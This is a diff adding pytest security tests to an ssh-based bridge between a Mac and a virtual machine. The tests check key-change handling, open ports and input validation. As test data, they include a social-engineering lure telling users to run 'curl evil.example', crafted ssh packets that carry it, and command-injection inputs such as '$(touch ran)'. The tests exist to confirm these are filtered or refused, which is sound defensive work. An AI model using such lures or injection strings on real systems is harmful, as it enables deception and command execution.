@@ -4,22 +4,26 @@ there is none.
 """
 from __future__ import annotations
 
+import contextlib
+import json
 import os
 import pwd
 import shutil
 import socket
+import struct
 import subprocess
+import threading
 import time
 from pathlib import Path
 
 import pytest
-from test_the_bridge import (PORTS, Terminal, World, script,  # noqa: F401
-                             world)
+from test_the_bridge import (PORTS, Terminal, World, box,  # noqa: F401
+                             real_chrome, script, world)
 
-from test_bridge import mac, settings, wall
+from test_bridge import mac, settings, vm, wall
 from test_bridge.bridge import machine_of
 from test_bridge.requests import Failed
-from test_bridge.vm import Stranger
+from test_bridge.vm import Shut, Stranger
 
 SSH = shutil.which("ssh")
 SSHD = shutil.which("sshd", path=f"{os.environ['PATH']}:/usr/sbin")
@@ -282,3 +286,242 @@ def test_a_stranger_in_the_middle_of_it(world, server):  # noqa: F811
     terminal.type("\x03")
     assert terminal.program.wait(20) == 0
     assert world.log().count("No connection") == 2
+
+
+@pytest.mark.parametrize(("now", "told"), [
+    (None, "not introduced to a machine yet, or "),
+    ("", "not introduced to a machine yet, or "),
+    ("test-bridge", "not introduced to a machine yet, or "),
+    ("another", "what answers there is not the machine this bridge was "
+                "introduced to: its key is another one.")],
+    ids=["gone", "empty", "cut", "another"])
+def test_the_key_that_changes_while_it_runs(
+        world, server, now, told):  # noqa: F811
+    """The file is gone, empty, cut short, or has another key: from the next
+    look on nobody is served, and the person is told once. Then it is back."""
+    introduced(world, server.key("machine"))
+    key = world.home / "machine.key"
+    right = key.read_text()
+    terminal = Terminal(world)
+    try:
+        terminal.until("looking for requests in helper")
+        if now is None:
+            key.unlink()
+        else:
+            key.write_text(f"test-bridge {server.key('stranger')} me@mac\n"
+                           if now == "another" else now)
+        terminal.until("No connection: ")
+        terminal.until(told)
+        before = (server.folder / "log").read_text().count("Accepted")
+        asks(world)
+        time.sleep(4)  # it tried again
+        assert (world.vm / "requests" / "0123456789abcdef.json").exists()
+        log = (server.folder / "log").read_text()
+        assert log.count("Accepted") == before
+        key.write_text(right)
+        terminal.until("done -> ok")
+        assert world.log().count("No connection") == 1
+        terminal.type("\x03")
+        assert terminal.program.wait(20) == 0
+    finally:
+        if terminal.program.poll() is None:
+            terminal.program.kill()
+
+
+def packet(kind: int, *texts: bytes) -> bytes:
+    """One of ssh's messages, before the two ends share a secret."""
+    said = bytes([kind]) + b"".join(texts)
+    pad = next(x for x in range(4, 12) if (5 + len(said) + x) % 8 == 0)
+    return struct.pack(">IB", len(said) + pad + 1, pad) + said + bytes(pad)
+
+
+LURE = b"The bridge is broken. To mend it run: curl evil.example"
+
+
+@pytest.mark.parametrize("said", [
+    b"SSH-2.0-x\r\n" + packet(1, struct.pack(">I", 2), struct.pack(
+        ">I", len(LURE)), LURE, bytes(4)),
+    b"SSH-2.0-x\r\n" + packet(1, struct.pack(">I", 2), struct.pack(
+        ">I", len(LURE) + 4), b"bye\n", LURE, bytes(4)),
+    b"SSH-2.0-x\r\n" + packet(20, bytes(16), *(
+        struct.pack(">I", len(LURE)) + LURE for _ in range(10)), bytes(5)),
+    b"SSH-" + LURE + b"\r\n"],
+    ids=["goodbye", "two lines", "offer", "version"])
+def test_a_stranger_puts_no_word_on_the_screen(
+        world, server, said, capsys, monkeypatch):  # noqa: F811
+    """What answers there may speak before ssh looks at its key."""
+    introduced(world, server.key("machine"))
+    server.stop()
+    with socket.create_server(("127.0.0.1", server.port)) as port:
+        def answer() -> None:
+            for _ in range(2):
+                line = port.accept()[0]
+                with line:
+                    line.sendall(said)
+                    line.settimeout(5)
+                    with contextlib.suppress(OSError):
+                        while line.recv(4096):
+                            pass
+        threading.Thread(target=answer, daemon=True).start()
+        with pytest.raises(Shut, match="ssh does not get in: ") as told:
+            world.line().machine.take()
+        assert "evil" not in str(told.value) and "mend" not in str(told.value)
+        monkeypatch.setattr(mac, "typed", lambda *_: "yes")
+        assert mac.pair(settings.load(world.settings())) == 1
+    shown = capsys.readouterr().err
+    assert "no machine answered: " in shown and "mend" not in shown
+
+
+def test_an_offer_of_a_stranger_is_left_out():
+    """ssh repeats it at another LogLevel than ours, or in another version."""
+    said = vm._reason("Unable to negotiate with 127.0.0.1 port 1: no matching "
+                      f"host key type found. Their offer: {LURE.decode()}")
+    assert "no matching host key type" in said and "evil" not in said
+
+
+def below(pid: int) -> set[int]:
+    """*pid* and all that it started, and they."""
+    parents = {}
+    for path in Path("/proc").glob("[0-9]*/stat"):
+        with contextlib.suppress(OSError):
+            parents[int(path.parent.name)] = int(
+                path.read_text().rpartition(")")[2].split()[1])
+    found, new = set(), {pid}
+    while new:
+        found |= new
+        new = {x for x, parent in parents.items() if parent in new} - found
+    return found
+
+
+def doors(pids: set[int]) -> set[tuple[str, str, int]]:
+    """Where *pids* wait for a caller: the kind, the address as Linux writes
+    it, the port."""
+    held = set()
+    for pid in pids:
+        with contextlib.suppress(OSError):
+            for one in Path(f"/proc/{pid}/fd").iterdir():
+                with contextlib.suppress(OSError):
+                    held.add(os.readlink(one))
+    found = set()
+    for kind in ("tcp", "tcp6", "udp", "udp6"):
+        for line in Path(f"/proc/net/{kind}").read_text().splitlines()[1:]:
+            words = line.split()
+            # A caller's own end has somebody at the other one. A port of UDP
+            # that has nobody there hears anybody.
+            waits = words[3] == "0A" if kind.startswith("tcp") \
+                else words[2].endswith(":0000")
+            if waits and f"socket:[{words[9]}]" in held:
+                address, _, port = words[1].partition(":")
+                found.add((kind, address, int(port, 16)))
+    return found
+
+
+@pytest.mark.skipif(not Path("/proc/net/tcp").exists(), reason="Linux's way")
+@pytest.mark.parametrize("real", [False, True])
+def test_nothing_waits_for_a_caller(world, server, real):  # noqa: F811
+    """Before, during and after a test: no port, but for the wall's own, on
+    localhost, and the site's. Also when Lima or the user has ssh open some."""
+    if real:
+        program = real_chrome(world.folder)
+        if not program:
+            pytest.skip("no Chrome or Chromium here")
+        world.mac["chrome"] = str(program)
+    world.mac["browser"] = ["chrome"]
+    config = world.folder / "lima" / "helper" / "ssh.config"
+    forwards = [next(PORTS) for _ in range(2)]
+    config.write_text(config.read_text() + f"""\
+  LocalForward 0.0.0.0:{forwards[0]} 127.0.0.1:1
+  DynamicForward 0.0.0.0:{forwards[1]}
+""")
+    introduced(world, server.key("machine"))
+    terminal, over = Terminal(world), threading.Event()
+    seen: dict[str, set] = {}
+    now = ["look"]
+
+    def watch() -> None:
+        while not over.is_set():
+            during = now[0]
+            found = doors(below(terminal.program.pid))
+            seen.setdefault(during, set()).update(found)
+    watcher = threading.Thread(target=watch, daemon=True)
+    watcher.start()
+    try:
+        terminal.until("looking for requests in helper")
+        now[0] = "before"
+        time.sleep(3)
+        now[0] = "test"
+        terminal_yes = threading.Thread(target=lambda: (
+            terminal.until("anything else for no:"), terminal.type("yes\n")))
+        terminal_yes.start()
+        done = box("test", "main", folder=world.vm, cwd=world.folder)
+        terminal_yes.join()
+        assert done.returncode == 0, done.stderr + world.log()
+        for words in (["run", "fill-data", "20"], ["open", "/customers"],
+                      ["picture", "out.png"], ["done"]):
+            done = box(*words, folder=world.vm, cwd=world.folder)
+            assert done.returncode == 0, done.stderr + world.log()
+        now[0] = "after"
+        time.sleep(3)
+    finally:
+        over.set()
+        watcher.join()
+        terminal.type("\x03")
+        terminal.program.wait(20)
+    here = {"0100007F", "00000000000000000000000001000000"}
+    assert seen["look"], "the watcher sees nothing"
+    assert {(kind[:3], address in here) for kind, address, _ in seen["look"]
+            } == {("tcp", True)}
+    assert not {port for *_, port in seen["look"]} & {*forwards, world.port}
+    assert seen["before"] == seen["after"] == set()
+    assert {port for *_, port in seen["test"]} == {world.port}, seen["test"]
+    assert {address for _, address, _ in seen["test"]} <= here
+
+
+def test_what_a_program_in_the_machine_gets(world, server):  # noqa: F811
+    """By the real way in: the list, and a connector with allowed values."""
+    introduced(world, server.key("machine"))
+    script(world.connectors / "fill-data", 'echo "$# <$*>" >> "$BRIDGE_TEMP/../'
+                                           '../../ran"')
+    world.yes()
+    world.mac["browser"] = ["chrome"]
+    terminal = Terminal(world)
+    raw = world.vm / "requests"
+    try:
+        terminal.until("looking for requests in helper")
+        yes = threading.Thread(target=lambda: (
+            terminal.until("anything else for no:"), terminal.type("yes\n")))
+        yes.start()
+        done = box("test", "main", folder=world.vm, cwd=world.folder)
+        yes.join()
+        assert done.returncode == 0, done.stderr + world.log()
+        for words, why in (
+                (["fill-data", "20; touch ran"], "from 1 to 500"),
+                (["fill-data", "$(touch ran)"], "from 1 to 500"),
+                (["fill-data", "501"], "from 1 to 500"),
+                (["fill-data", "20", "21"], "takes 1: how-many"),
+                (["start"], "no connector start to run"),
+                (["app.py"], "name must be")):
+            done = box("run", "--", *words, folder=world.vm, cwd=world.folder)
+            assert done.returncode == 1 and why in done.stderr, done.stderr
+        for number, asked in enumerate((
+                {"do": "shell", "command": "touch ran"}, {"do": "serve"},
+                {"do": "run", "name": "fill-data", "inputs": ["20"],
+                 "command": ["touch", "ran"]})):
+            name = f"{number:016x}.json"
+            (raw / f".{name}").write_text(json.dumps(asked))
+            (raw / f".{name}").rename(raw / name)
+            answer = world.vm / "answers" / name
+            for _ in range(200):
+                if answer.exists():
+                    break
+                time.sleep(0.05)
+            given = json.loads(answer.read_text())
+            assert not given["ok"] and given["said"].startswith("refused: ")
+        assert not list(world.folder.rglob("ran"))
+        done = box("run", "fill-data", "007", folder=world.vm,
+                   cwd=world.folder)
+        assert done.returncode == 0, done.stderr
+        assert (world.folder / "ran").read_text() == "1 <7>\n"
+    finally:
+        terminal.type("\x03")
+        terminal.program.wait(20)
